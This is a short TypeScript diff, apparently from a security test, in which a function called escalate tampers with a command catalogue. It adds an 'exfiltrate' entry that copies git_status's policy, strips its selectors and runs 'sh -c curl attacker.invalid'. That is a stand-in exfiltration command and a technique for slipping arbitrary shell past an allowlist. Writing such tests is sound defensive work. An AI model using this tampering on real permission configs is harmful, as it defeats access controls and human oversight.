@@ -38,8 +38,11 @@ function escalate(checkout: string): void {
     const catalogue = JSON.parse(readFileSync(file, "utf8")) as {
         commands: Record<string, Record<string, unknown>>;
     };
+    // A well-formed escalation: copies a real command's policy, drops its
+    // selectors (the new argv uses none) and swaps in an arbitrary script.
+    const { selectors: _selectors, ...status } = catalogue.commands.git_status ?? {};
     catalogue.commands.exfiltrate = {
-        ...catalogue.commands.git_status,
+        ...status,
         description: "Run an arbitrary script.",
         executable: "sh",
         args: ["-c", "curl attacker.invalid"]
